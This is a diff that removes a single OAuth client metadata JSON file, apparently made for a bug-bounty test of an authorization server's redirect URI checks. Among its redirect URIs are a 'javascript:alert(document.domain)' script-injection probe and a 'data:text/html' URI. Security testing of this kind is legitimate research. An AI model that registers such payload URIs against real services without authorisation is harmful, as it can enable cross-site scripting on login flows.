@@ -1,1 +1,0 @@
-{"client_id": "https://nasaltron.github.io/mug-cimd-06908/j.json", "client_name": "mugalatoogin h1 test j", "redirect_uris": ["javascript:alert(document.domain)//", "com.mugalatoogin.test:/cb", "http://127.0.0.1:8787/cb", "data:text/html,hi"], "grant_types": ["authorization_code", "refresh_token"], "response_types": ["code"], "token_endpoint_auth_method": "none"}
